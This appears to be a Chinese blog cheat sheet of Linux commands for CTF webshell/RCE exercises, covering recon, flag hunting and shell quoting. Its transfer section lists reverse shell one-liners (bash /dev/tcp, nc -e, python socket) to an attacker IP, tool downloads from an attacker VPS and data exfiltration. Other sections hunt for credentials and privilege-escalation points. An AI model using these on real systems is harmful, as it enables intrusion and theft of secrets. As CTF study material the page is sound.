@@ -1,0 +1,860 @@
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+    <meta charset="UTF-8">
+<meta name="viewport"
+      content="width=device-width, initial-scale=1.0, maximum-scale=1.0, minimum-scale=1.0">
+<meta http-equiv="X-UA-Compatible" content="ie=edge">
+
+    <meta name="author" content="John Doe">
+
+
+
+
+
+<title>Linux命令速查表（考场版） | 菜菜のblog</title>
+
+
+
+    <link rel="icon" href="/favicon.ico">
+
+
+
+
+    <!-- stylesheets list from _config.yml -->
+    
+    <link rel="stylesheet" href="/css/style.css">
+    
+
+
+
+    <!-- scripts list from _config.yml -->
+    
+    <script src="/js/script.js"></script>
+    
+    <script src="/js/tocbot.min.js"></script>
+    
+
+
+
+    
+    
+        
+    
+
+
+<meta name="generator" content="Hexo 8.1.2"></head>
+
+<body>
+    <script>
+        // this function is used to check current theme before page loaded.
+        (() => {
+            const pagebody = document.getElementsByTagName('body')[0]
+
+            function setTheme(status) {
+
+                if (status === 'dark') {
+                    window.sessionStorage.theme = 'dark'
+                    pagebody.classList.add('dark-theme');
+
+                } else if (status === 'light') {
+                    window.sessionStorage.theme = 'light'
+                    pagebody.classList.remove('dark-theme');
+                }
+            };
+
+            setTheme(window.sessionStorage.theme)
+        })();
+    </script>
+
+    <div class="wrapper">
+        <header>
+    <nav class="navbar">
+        <div class="container">
+            <div class="navbar-header header-logo"><a href="/">saisi&#39;s Blog</a></div>
+            <div class="menu navbar-right">
+                
+                <a class="menu-item" href="/archives">Posts</a>
+                
+                <a class="menu-item" href="/category">Categories</a>
+                
+                <a class="menu-item" href="/tag">Tags</a>
+                
+                <a class="menu-item" href="/about">About</a>
+                
+                
+                <input id="switch_default" type="checkbox" class="switch_default">
+                <label for="switch_default" class="toggleBtn"></label>
+            </div>
+        </div>
+    </nav>
+
+    
+    <nav class="navbar-mobile" id="nav-mobile">
+        <div class="container">
+            <div class="navbar-header">
+                <div>
+                    <a href="/">saisi&#39;s Blog</a><a id="mobile-toggle-theme">·&nbsp;Light</a>
+                </div>
+                <div class="menu-toggle" onclick="mobileBtn()">
+                    <svg class="menu-icon" xmlns="http://www.w3.org/2000/svg" width="32" height="32" viewBox="0 0 24 24"><path fill="currentColor" d="M4.5 17.27q-.213 0-.356-.145T4 16.768t.144-.356t.356-.143h15q.213 0 .356.144q.144.144.144.357t-.144.356t-.356.143zm0-4.77q-.213 0-.356-.144T4 11.999t.144-.356t.356-.143h15q.213 0 .356.144t.144.357t-.144.356t-.356.143zm0-4.77q-.213 0-.356-.143Q4 7.443 4 7.23t.144-.356t.356-.143h15q.213 0 .356.144T20 7.23t-.144.356t-.356.144z"/></svg>
+                    <svg class="close-icon" xmlns="http://www.w3.org/2000/svg" width="32" height="32" viewBox="0 0 24 24"><!-- Icon from Material Symbols Light by Google - https://github.com/google/material-design-icons/blob/master/LICENSE --><path fill="currentColor" d="m12 12.708l-5.246 5.246q-.14.14-.344.15t-.364-.15t-.16-.354t.16-.354L11.292 12L6.046 6.754q-.14-.14-.15-.344t.15-.364t.354-.16t.354.16L12 11.292l5.246-5.246q.14-.14.345-.15q.203-.01.363.15t.16.354t-.16.354L12.708 12l5.246 5.246q.14.14.15.345q.01.203-.15.363t-.354.16t-.354-.16z"/></svg>
+                </div>
+            </div>
+            <div class="menu" id="mobile-menu">
+                
+                <a class="menu-item" href="/archives">Posts</a>
+                
+                <a class="menu-item" href="/category">Categories</a>
+                
+                <a class="menu-item" href="/tag">Tags</a>
+                
+                <a class="menu-item" href="/about">About</a>
+                
+            </div>
+        </div>
+    </nav>
+
+</header>
+<script>
+    var mobileBtn = function f() {
+        var toggleMenu = document.getElementsByClassName("menu-toggle")[0];
+        var mobileMenu = document.getElementById("mobile-menu");
+        if (toggleMenu.classList.contains("active")) {
+            toggleMenu.classList.remove("active")
+            mobileMenu.classList.remove("active")
+        } else {
+            toggleMenu.classList.add("active")
+            mobileMenu.classList.add("active")
+        }
+    }
+</script>
+            <div class="main">
+                <div class="container">
+    
+    
+        <div class="post-toc">
+    <div class="tocbot-list">
+    </div>
+    <div class="tocbot-list-menu">
+        <a class="tocbot-toc-expand" onclick="expand_toc()">Expand all</a>
+        <a onclick="go_top()">Back to top</a>
+        <a onclick="go_bottom()">Go to bottom</a>
+    </div>
+</div>
+
+<script>
+    var tocbot_timer;
+    var DEPTH_MAX = 6; // 为 6 时展开所有
+    var tocbot_default_config = {
+        tocSelector: '.tocbot-list',
+        contentSelector: '.post-content',
+        headingSelector: 'h1, h2, h3, h4, h5',
+        orderedList: false,
+        scrollSmooth: true,
+        onClick: extend_click,
+    };
+
+    function extend_click() {
+        clearTimeout(tocbot_timer);
+        tocbot_timer = setTimeout(function() {
+            tocbot.refresh(obj_merge(tocbot_default_config, {
+                hasInnerContainers: true
+            }));
+        }, 420); // 这个值是由 tocbot 源码里定义的 scrollSmoothDuration 得来的
+    }
+
+    document.ready(function() {
+        tocbot.init(obj_merge(tocbot_default_config, {
+            collapseDepth: 1
+        }));
+    });
+
+    function expand_toc() {
+        var b = document.querySelector('.tocbot-toc-expand');
+        var expanded = b.getAttribute('data-expanded');
+        expanded ? b.removeAttribute('data-expanded') : b.setAttribute('data-expanded', true);
+        tocbot.refresh(obj_merge(tocbot_default_config, {
+            collapseDepth: expanded ? 1 : DEPTH_MAX
+        }));
+        b.innerText = expanded ? 'Expand all' : 'Collapse all';
+    }
+
+    function go_top() {
+        window.scrollTo(0, 0);
+    }
+
+    function go_bottom() {
+        window.scrollTo(0, document.body.scrollHeight);
+    }
+
+    function obj_merge(target, source) {
+        for (var item in source) {
+            if (source.hasOwnProperty(item)) {
+                target[item] = source[item];
+            }
+        }
+        return target;
+    }
+</script>
+    
+
+    
+    <article class="post-wrap">
+        <header class="post-header">
+            <h1 class="post-title">Linux命令速查表（考场版）</h1>
+            
+                <div class="post-meta">
+                    
+                        Author: <a itemprop="author" rel="author" href="/">John Doe</a>
+                    
+
+                    
+                        <span class="post-time">
+                        Date: <a href="#">November 27, 2026&nbsp;&nbsp;10:00:00</a>
+                        </span>
+                    
+                    
+                        <span class="post-category">
+                    Category:
+                            
+                                <a href="/categories/Web%E5%AE%89%E5%85%A8/">Web安全</a>
+                            
+                        </span>
+                    
+                </div>
+            
+        </header>
+
+        <div class="post-content">
+            <h1 id="Linux命令速查表（考场版）"><a href="#Linux命令速查表（考场版）" class="headerlink" title="Linux命令速查表（考场版）"></a>Linux命令速查表（考场版）</h1><blockquote>
+<p>使用场景：webshell &#x2F; RCE 拿到命令执行后快速查询，按”要干什么”分区。<br>概念澄清：<strong>Linux&#x3D;内核，shell&#x3D;翻译官（bash&#x2F;sh&#x2F;ash&#x2F;zsh），命令&#x3D;小程序</strong>。拿到 shell 后敲的就是目标机的 shell 命令；CTF 容器常见 Debian(bash) 或 Alpine(ash&#x2F;BusyBox，部分参数被裁剪)。</p>
+</blockquote>
+<hr>
+<h2 id="1-拿到-shell-先打五枪（固定侦察序列）"><a href="#1-拿到-shell-先打五枪（固定侦察序列）" class="headerlink" title="1. 拿到 shell 先打五枪（固定侦察序列）"></a>1. 拿到 shell 先打五枪（固定侦察序列）</h2><table>
+<thead>
+<tr>
+<th>命令</th>
+<th>看什么</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>id</code> &#x2F; <code>whoami</code></td>
+<td>我是谁（几乎必是 www-data，决定能读什么）</td>
+</tr>
+<tr>
+<td><code>pwd</code></td>
+<td>我在哪个目录</td>
+</tr>
+<tr>
+<td><code>uname -a; cat /etc/os-release</code></td>
+<td>内核版本（提权用）+ 发行版</td>
+</tr>
+<tr>
+<td><code>ps aux</code></td>
+<td>跑着什么服务（nginx&#x2F;php-fpm&#x2F;mysql 全家福一眼看穿）</td>
+</tr>
+<tr>
+<td><code>netstat -tlnp</code> 或 <code>ss -tlnp</code></td>
+<td>监听端口反推架构（9000&#x3D;php-fpm，3306&#x3D;mysql）</td>
+</tr>
+</tbody></table>
+<h2 id="2-目录与文件"><a href="#2-目录与文件" class="headerlink" title="2. 目录与文件"></a>2. 目录与文件</h2><table>
+<thead>
+<tr>
+<th>命令</th>
+<th>用途</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>ls -la</code></td>
+<td>列全部文件含隐藏，带权限&#x2F;字节数&#x2F;时间戳（forensics 三件套）</td>
+</tr>
+<tr>
+<td><code>ls -laR 目录</code></td>
+<td>递归列整棵树</td>
+</tr>
+<tr>
+<td><code>cd 路径</code></td>
+<td>切目录（webshell 里不跨请求保留！）</td>
+</tr>
+<tr>
+<td><code>file 文件</code></td>
+<td>判断文件真实类型（图片马一眼现形）</td>
+</tr>
+<tr>
+<td><code>stat 文件</code></td>
+<td>详细时间戳（访问&#x2F;修改&#x2F;变更三个时间）</td>
+</tr>
+<tr>
+<td><code>wc -l 文件</code></td>
+<td>数行数</td>
+</tr>
+<tr>
+<td><code>mkdir</code> <code>touch</code> <code>cp</code> <code>mv</code> <code>rm -rf</code></td>
+<td>建目录&#x2F;建空文件&#x2F;复制&#x2F;移动&#x2F;删除</td>
+</tr>
+<tr>
+<td><code>chmod +x 文件</code></td>
+<td>加执行权限（下载的工具记得加）</td>
+</tr>
+</tbody></table>
+<h2 id="3-读文件（含-cat-被黑名单时的全家桶替代）"><a href="#3-读文件（含-cat-被黑名单时的全家桶替代）" class="headerlink" title="3. 读文件（含 cat 被黑名单时的全家桶替代）"></a>3. 读文件（含 cat 被黑名单时的全家桶替代）</h2><table>
+<thead>
+<tr>
+<th>命令</th>
+<th>说明</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>cat 文件</code></td>
+<td>首选，全文输出</td>
+</tr>
+<tr>
+<td><code>tac 文件</code></td>
+<td>倒序逐行输出</td>
+</tr>
+<tr>
+<td><code>head -n 20</code> &#x2F; <code>tail -n 20</code></td>
+<td>只看头 20 行 &#x2F; 尾 20 行</td>
+</tr>
+<tr>
+<td><code>nl 文件</code></td>
+<td>带行号输出</td>
+</tr>
+<tr>
+<td><code>od -c 文件</code></td>
+<td>八进制&#x2F;字符形式（看二进制、看隐藏字符）</td>
+</tr>
+<tr>
+<td><code>sort</code> &#x2F; <code>uniq</code></td>
+<td>排序 &#x2F; 去重（也能当 cat 用）</td>
+</tr>
+<tr>
+<td><code>sed -n &#39;1,20p&#39; 文件</code></td>
+<td>打印 1-20 行</td>
+</tr>
+<tr>
+<td><code>awk &#39;{print}&#39; 文件</code></td>
+<td>逐行打印</td>
+</tr>
+<tr>
+<td><code>strings 文件</code></td>
+<td>抽取二进制里的可读字符串</td>
+</tr>
+<tr>
+<td><code>base64 文件</code></td>
+<td>转 base64 文本（二进制文件带出服务器用）</td>
+</tr>
+<tr>
+<td><code>grep &#39;&#39; 文件</code></td>
+<td>空模式匹配所有行 &#x3D; 变相 cat</td>
+</tr>
+<tr>
+<td><code>more</code> &#x2F; <code>less</code></td>
+<td>⚠️ 交互式分页，webshell 里会挂，别用</td>
+</tr>
+</tbody></table>
+<h2 id="4-搜索三件套"><a href="#4-搜索三件套" class="headerlink" title="4. 搜索三件套"></a>4. 搜索三件套</h2><table>
+<thead>
+<tr>
+<th>命令</th>
+<th>用途</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>find / -name &quot;*flag*&quot; 2&gt;/dev/null</code></td>
+<td>按<strong>名字</strong>找文件（全盘扫必带降噪）</td>
+</tr>
+<tr>
+<td><code>find /var/www -name &quot;*.php&quot; -type f</code></td>
+<td>限定目录+类型（f&#x3D;文件 d&#x3D;目录）</td>
+</tr>
+<tr>
+<td><code>grep -r &quot;ctfshow{&quot; /var/www 2&gt;/dev/null</code></td>
+<td>按<strong>内容</strong>递归找</td>
+</tr>
+<tr>
+<td><code>grep -in &quot;flag&quot; 文件</code></td>
+<td>-i 忽略大小写，-n 带行号</td>
+</tr>
+<tr>
+<td><code>grep -v &quot;注释&quot; 文件</code></td>
+<td>反选（排除含某词的行）</td>
+</tr>
+<tr>
+<td><code>which 命令</code> &#x2F; <code>whereis 命令</code></td>
+<td>某命令的二进制在哪（判断有没有 curl&#x2F;python 可用）</td>
+</tr>
+<tr>
+<td><code>find / -name flag.php -exec cat {} \;</code></td>
+<td>找到即读出，一步到位</td>
+</tr>
+<tr>
+<td><code>cat $(find / -name &quot;*flag*&quot; 2&gt;/dev/null)</code></td>
+<td>同上，命令替换版</td>
+</tr>
+</tbody></table>
+<h2 id="5-flag-常藏点清单（按命中率排序）"><a href="#5-flag-常藏点清单（按命中率排序）" class="headerlink" title="5. flag 常藏点清单（按命中率排序）"></a>5. flag 常藏点清单（按命中率排序）</h2><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br></pre></td><td class="code"><pre><span class="line">/var/www/html/flag.php      ← ctf.show 惯例，$flag 变量里，必须 cat 源码</span><br><span class="line">/flag  /flag.php  /flag.txt  ← 根目录系</span><br><span class="line">env  /  printenv            ← 环境变量里！最容易漏</span><br><span class="line">/proc/1/environ             ← 1号进程的环境变量</span><br><span class="line">~  /root  /home/*/          ← 家目录（www-data 常读不了 /root）</span><br><span class="line">/tmp  /var/tmp              ← 临时目录</span><br><span class="line">grep -r &quot;flag&#123;&quot; / 2&gt;/dev/null   ← 全都找不到时的核弹</span><br></pre></td></tr></table></figure>
+
+<h2 id="6-进程-端口-网络"><a href="#6-进程-端口-网络" class="headerlink" title="6. 进程 &#x2F; 端口 &#x2F; 网络"></a>6. 进程 &#x2F; 端口 &#x2F; 网络</h2><table>
+<thead>
+<tr>
+<th>命令</th>
+<th>用途</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>ps aux | grep nginx</code></td>
+<td>找特定进程</td>
+</tr>
+<tr>
+<td><code>kill -9 PID</code></td>
+<td>杀进程</td>
+</tr>
+<tr>
+<td><code>netstat -tlnp</code> &#x2F; <code>ss -tlnp</code></td>
+<td>监听端口（t&#x3D;TCP l&#x3D;监听 n&#x3D;数字 p&#x3D;进程）</td>
+</tr>
+<tr>
+<td><code>ip addr</code> &#x2F; <code>ifconfig</code></td>
+<td>本机 IP（看有没有内网第二块网卡&#x3D;内网渗透入口）</td>
+</tr>
+<tr>
+<td><code>cat /etc/hosts</code></td>
+<td>主机名映射（常藏内网机器线索）</td>
+</tr>
+<tr>
+<td><code>curl http://x.x.x.x</code> &#x2F; <code>wget</code></td>
+<td>请求内网&#x2F;下载工具</td>
+</tr>
+<tr>
+<td><code>ping -c 4 IP</code></td>
+<td>连通性（Linux 的 ping 默认无限，必带 -c）</td>
+</tr>
+</tbody></table>
+<h2 id="7-写入-传输-带出"><a href="#7-写入-传输-带出" class="headerlink" title="7. 写入 &#x2F; 传输 &#x2F; 带出"></a>7. 写入 &#x2F; 传输 &#x2F; 带出</h2><table>
+<thead>
+<tr>
+<th>命令</th>
+<th>用途</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>echo &#39;内容&#39; &gt; 文件</code></td>
+<td>覆盖写入（服务器上直接生成马，免上传）</td>
+</tr>
+<tr>
+<td><code>echo &#39;内容&#39; &gt;&gt; 文件</code></td>
+<td>追加写入</td>
+</tr>
+<tr>
+<td><code>wget http://我的VPS/工具 -O /tmp/工具</code></td>
+<td>拉工具进服务器</td>
+</tr>
+<tr>
+<td><code>base64 文件</code></td>
+<td>二进制转文本，从 HTTP 响应直接抄走</td>
+</tr>
+<tr>
+<td><code>tar czf - 目录 | base64</code></td>
+<td>打包整个目录带出</td>
+</tr>
+<tr>
+<td><code>python3 -m http.server 8000</code></td>
+<td>目标机秒变文件服务器（浏览器直接下载）</td>
+</tr>
+</tbody></table>
+<p><strong>反弹 shell（考场按需）</strong>：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># 目标机执行（我的VPS先监听: nc -lvnp 4444，D:\CTFTools 有 ncat）</span></span><br><span class="line">bash -i &gt;&amp; /dev/tcp/我的IP/4444 0&gt;&amp;1</span><br><span class="line"><span class="comment"># bash 被禁时:</span></span><br><span class="line">nc 我的IP 4444 -e /bin/sh</span><br><span class="line">python3 -c <span class="string">&#x27;import socket,subprocess,os;s=socket.socket();s.connect((&quot;我的IP&quot;,4444));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call([&quot;/bin/sh&quot;,&quot;-i&quot;])&#x27;</span></span><br></pre></td></tr></table></figure>
+
+<h2 id="8-提权侦察（www-data-→-root）"><a href="#8-提权侦察（www-data-→-root）" class="headerlink" title="8. 提权侦察（www-data → root）"></a>8. 提权侦察（www-data → root）</h2><table>
+<thead>
+<tr>
+<th>命令</th>
+<th>找什么</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>sudo -l</code></td>
+<td>我能以 root 跑什么命令（有就直接用）</td>
+</tr>
+<tr>
+<td><code>find / -perm -4000 -type f 2&gt;/dev/null</code></td>
+<td>SUID 文件（以属主权限执行，经典提权点）</td>
+</tr>
+<tr>
+<td><code>getcap -r / 2&gt;/dev/null</code></td>
+<td>有 capabilities 的文件</td>
+</tr>
+<tr>
+<td><code>ls -la /etc/cron*</code></td>
+<td>定时任务（能写脚本&#x3D;等 root 来执行）</td>
+</tr>
+<tr>
+<td><code>cat /etc/passwd | grep -v nologin</code></td>
+<td>有哪些真实用户</td>
+</tr>
+<tr>
+<td><code>find / -name &quot;id_rsa&quot; 2&gt;/dev/null</code></td>
+<td>私钥泄露</td>
+</tr>
+<tr>
+<td><code>cat ~/.bash_history</code> &#x2F; <code>cat /home/*/.mysql_history</code></td>
+<td>历史命令里的密码</td>
+</tr>
+</tbody></table>
+<h2 id="9-webshell-里用命令的六条生存法则"><a href="#9-webshell-里用命令的六条生存法则" class="headerlink" title="9. webshell 里用命令的六条生存法则"></a>9. webshell 里用命令的六条生存法则</h2><ol>
+<li><strong>每次 <code>?a=</code> 都是全新 shell</strong>：<code>cd</code> 不跨请求保留 → 用绝对路径或 <code>cd /tmp &amp;&amp; ls</code> 一条串完</li>
+<li><strong>串联符</strong>：<code>;</code> 挨个执行 &#x2F; <code>&amp;&amp;</code> 前者成才执行后者 &#x2F; <code>||</code> 前者败才执行后者 &#x2F; <code>|</code> 管道（前者输出喂后者）</li>
+<li><strong>URL 编码</strong>：空格→<code>%20</code>；<code>#</code> <code>&amp;</code> <code>?</code> 出现在命令里必须编码，否则被当 URL 结构截断</li>
+<li><strong>交互式命令是禁区</strong>：<code>vi</code> <code>top</code> <code>less</code> 会挂死 → 用 <code>cat</code> <code>head</code> <code>ps aux</code> 替代</li>
+<li><strong>降噪</strong>：<code>2&gt;/dev/null</code> 把报错扔垃圾桶（stderr&#x3D;2号流），find&#x2F;grep 全盘扫标配</li>
+<li><strong>命令替换</strong>：<code>$(命令)</code> 把结果嵌进另一条命令</li>
+</ol>
+<h2 id="10-引号与转义：什么时候加引号"><a href="#10-引号与转义：什么时候加引号" class="headerlink" title="10. 引号与转义：什么时候加引号"></a>10. 引号与转义：什么时候加引号</h2><p><strong>原理一句话</strong>：shell 执行命令前会对”裸字符”做三件事——<code>$</code>变量展开、空格分词、<code>*?</code>通配符展开（glob）。引号的作用就是<strong>阻止 shell 提前动手</strong>，把参数原样交给程序，让程序自己解释 <code>*</code> 的含义。</p>
+<h3 id="10-1-三种保护强度"><a href="#10-1-三种保护强度" class="headerlink" title="10.1 三种保护强度"></a>10.1 三种保护强度</h3><table>
+<thead>
+<tr>
+<th>写法</th>
+<th>保护强度</th>
+<th>关掉什么</th>
+<th>保留什么</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>裸奔（无引号）</td>
+<td>无</td>
+<td>—</td>
+<td>全开：<code>$</code>展开、空格分词、<code>*</code>glob</td>
+</tr>
+<tr>
+<td><code>&quot;...&quot;</code> 双引号</td>
+<td>中</td>
+<td>空格分词、<code>*</code>glob</td>
+<td><code>$</code>变量、<code>`</code>&#x2F;<code>$()</code>命令替换、<code>\</code>转义仍生效</td>
+</tr>
+<tr>
+<td><code>&#39;...&#39;</code> 单引号</td>
+<td><strong>满</strong></td>
+<td><strong>一切</strong>，所见即所得</td>
+<td>什么都不剩，字面即字面</td>
+</tr>
+</tbody></table>
+<p><code>\</code> 反斜杠 &#x3D; 单字符保镖：只保紧随其后的**一个**字符（<code>\*</code> &#x3D; 一个字面星号）。</p>
+<h3 id="10-2-不加引号的翻车现场（为什么-name-flag-要加引号）"><a href="#10-2-不加引号的翻车现场（为什么-name-flag-要加引号）" class="headerlink" title="10.2 不加引号的翻车现场（为什么 -name &quot;*flag*&quot; 要加引号）"></a>10.2 不加引号的翻车现场（为什么 <code>-name &quot;*flag*&quot;</code> 要加引号）</h3><p><code>-name</code> 的参数是给 find 的<strong>匹配模式</strong>，<code>*</code> 是 find 自己的通配符。问题在于：<strong>shell 比 find 先碰到这个 <code>*</code></strong>。</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">find / -name *flag*        ← 没加引号</span><br></pre></td></tr></table></figure>
+
+<p>shell 执行前会先在<strong>当前目录</strong>做 glob 匹配 <code>*flag*</code>，两种命运：</p>
+<p><strong>命运A（翻车）</strong>：当前目录恰好有 <code>myflag.txt</code> → shell 把 <code>*flag*</code> 替换成 <code>myflag.txt</code> 传给 find：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">find / -name myflag.txt    ← 模糊匹配变成了精确匹配！全盘找 flag 的意图报废</span><br></pre></td></tr></table></figure>
+
+<p><strong>命运B（侥幸）</strong>：当前目录没有任何匹配文件 → shell 不展开，原样把 <code>*flag*</code> 丢给 find，效果碰巧等价于加引号。</p>
+<blockquote>
+<p>不加引号 &#x3D; <strong>薛定谔的 payload</strong>：能不能用取决于当前目录里有什么文件，CTF 里这种不稳定因素等于定时炸弹。webshell 的当前目录是 <code>/upload/</code>——你自己传过什么文件心里有数，但靶场环境一变就翻车。</p>
+</blockquote>
+<p><strong>加引号（单双皆可）的目的</strong>：阻止 shell 提前展开，让 <code>*flag*</code> 原样传给 find，由 find 自己做文件名匹配——<strong>稳定、不受当前目录影响，标准写法</strong>。</p>
+<h3 id="10-3-的四种写法总表"><a href="#10-3-的四种写法总表" class="headerlink" title="10.3 * 的四种写法总表"></a>10.3 <code>*</code> 的四种写法总表</h3><table>
+<thead>
+<tr>
+<th>写法</th>
+<th>shell 层发生了什么</th>
+<th>传给 find&#x2F;cat 的</th>
+<th>稳定性</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>*flag*</code> 裸</td>
+<td>glob：有匹配→替换成文件名；无匹配→放行字面量</td>
+<td>看运气</td>
+<td>❌ 薛定谔</td>
+</tr>
+<tr>
+<td><code>&quot;*flag*&quot;</code></td>
+<td>星号定格</td>
+<td><code>*flag*</code></td>
+<td>✅ 标准写法</td>
+</tr>
+<tr>
+<td><code>&#39;*flag*&#39;</code></td>
+<td>星号定格（更硬）</td>
+<td><code>*flag*</code></td>
+<td>✅</td>
+</tr>
+<tr>
+<td><code>\*flag\*</code></td>
+<td>逐字符转义</td>
+<td><code>*flag*</code></td>
+<td>✅ 引号被 ban 时的替代</td>
+</tr>
+</tbody></table>
+<blockquote>
+<p><code>cat /var/www/html/flag*</code> 裸奔能用是因为：webshell 当前目录是 upload&#x2F;，那里没有 flag 开头的文件 → 命运B。<strong>知道为什么能用才敢用，不知道就老实加引号</strong>。</p>
+</blockquote>
+<h3 id="10-4-引号被过滤时：反斜杠转义（web156-实战场景）"><a href="#10-4-引号被过滤时：反斜杠转义（web156-实战场景）" class="headerlink" title="10.4 引号被过滤时：反斜杠转义（web156 实战场景）"></a>10.4 引号被过滤时：反斜杠转义（web156 实战场景）</h3><p>双引号被内容过滤拦了（web156 实锤），用 <code>\*</code> 逐字符转义，shell 层完全等价：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">find / -name \*flag\* 2&gt;/dev/null      ≡      find / -name &quot;*flag*&quot; 2&gt;/dev/null</span><br></pre></td></tr></table></figure>
+
+<h3 id="10-5-PHP-双引号的坑：两层转义，谁吃反斜杠？"><a href="#10-5-PHP-双引号的坑：两层转义，谁吃反斜杠？" class="headerlink" title="10.5 PHP 双引号的坑：两层转义，谁吃反斜杠？"></a>10.5 PHP 双引号的坑：两层转义，谁吃反斜杠？</h3><p>写到 <code>system()</code> 里时，命令字符串外面还有一层 PHP 引号——<strong>每层引号只对自己的解释器负责</strong>：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">PHP 层先解析你写的字符串 → 剥掉 PHP 引号 → 字符流交给 sh → sh 再按自己的规则解析</span><br></pre></td></tr></table></figure>
+
+<p><strong>关键规则（很多人搞错）</strong>：PHP 的单引号<strong>和双引号</strong>，遇到<strong>不认识的转义序列</strong>（<code>\*</code> 就是），<strong>反斜杠连同字符一起原样保留</strong>——PHP 不吃这个反斜杠。所以三种写法<strong>全部等价、全部可用</strong>：</p>
+<figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line"><span class="title function_ invoke__">system</span>(<span class="string">&quot;find / -name \*flag\* 2&gt;/dev/null&quot;</span>);   <span class="comment">// PHP原样保留\* → sh收到\* → find收到*</span></span><br><span class="line"><span class="title function_ invoke__">system</span>(<span class="string">&quot;find -name \\*flag\\* 2&gt;/dev/null&quot;</span>);   <span class="comment">// PHP把\\变\ → sh收到\* → 同上</span></span><br><span class="line"><span class="title function_ invoke__">system</span>(<span class="string">&#x27;find / -name \*flag\* 2&gt;/dev/null&#x27;</span>);   <span class="comment">// PHP原样 → 同上</span></span><br></pre></td></tr></table></figure>
+
+<blockquote>
+<p>⚠️ <strong>纠错网传说法</strong>：常见教程说”PHP 双引号里 <code>\*</code> 会被解析掉、必须写 <code>\\*</code>“——不成立，PHP 对未识别转义保留反斜杠（官方手册 strings 一节）。<strong>不信教程信实测</strong>，靶机上跑这行验证：</p>
+<figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="meta">&lt;?=</span> <span class="title function_ invoke__">var_dump</span>(<span class="string">&quot;\*&quot;</span> === <span class="string">&#x27;\*&#x27;</span>);    <span class="comment">// 返回 true = 两种引号都保留了反斜杠</span></span><br></pre></td></tr></table></figure></blockquote>
+<p><strong>PHP 双引号真正的坑</strong>是它<strong>认识</strong>的那些序列——这才是选单引号包命令的理由：</p>
+<table>
+<thead>
+<tr>
+<th>PHP 双引号里写</th>
+<th>PHP 会把它变成</th>
+<th>后果</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>$xxx</code></td>
+<td>变量值（不存在则空）</td>
+<td>命令里的 <code>$</code> 遭殃</td>
+</tr>
+<tr>
+<td><code>\n</code> <code>\t</code></td>
+<td>真换行&#x2F;制表符</td>
+<td>命令被腰斩</td>
+</tr>
+<tr>
+<td><code>\$</code> <code>\&quot;</code></td>
+<td><code>$</code> <code>&quot;</code></td>
+<td>需要刻意转义才能保住</td>
+</tr>
+<tr>
+<td><code>\*</code>（及一切未识别序列）</td>
+<td><strong>原样保留 <code>\*</code></strong></td>
+<td>无害 ✓</td>
+</tr>
+</tbody></table>
+<p>→ <strong>口诀：PHP 层用单引号包整条命令</strong>（单引号里只有 <code>\&#39;</code> <code>\\</code> 两个特例），shell 层的引号&#x2F;转义怎么写全归 shell 管，两层互不干扰：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line">PHP:  &lt;?= system(&#x27;cat $(find / -name \*flag\* 2&gt;/dev/null)&#x27;);</span><br><span class="line">              └ PHP单引号：内容原封不动交给 sh</span><br><span class="line">                sh 收到: cat $(find / -name \*flag\* 2&gt;/dev/null)</span><br><span class="line">                  $( ) = shell命令替换    \* = shell转义</span><br></pre></td></tr></table></figure>
+
+<h3 id="10-6-引号使用速判"><a href="#10-6-引号使用速判" class="headerlink" title="10.6 引号使用速判"></a>10.6 引号使用速判</h3><table>
+<thead>
+<tr>
+<th>场景</th>
+<th>怎么写</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>参数含 <code>*</code> <code>?</code> <code>[</code> glob 通配符</td>
+<td><strong>必须加引号</strong>（或 <code>\*</code> 转义），防 shell 提前展开</td>
+</tr>
+<tr>
+<td>参数含空格</td>
+<td><strong>必须加引号</strong>，否则被分词拆成多个参数</td>
+</tr>
+<tr>
+<td>参数含 <code>$</code> 且要字面</td>
+<td>单引号（双引号里 <code>$</code> 会展开）</td>
+</tr>
+<tr>
+<td>纯字母数字参数（如 <code>-name flag</code>）</td>
+<td>引号可加可不加，裸奔安全</td>
+</tr>
+<tr>
+<td>引号被上传过滤 ban 了</td>
+<td><code>\*</code> 逐字符转义替代</td>
+</tr>
+<tr>
+<td>webshell 写马</td>
+<td><strong>PHP 单引号包整条命令</strong>，内部转义交给 shell</td>
+</tr>
+</tbody></table>
+<p><strong>总口诀：要展开用双引号，要字面用单引号，拿不准就用单引号——单引号永远不会给你惊吓。</strong></p>
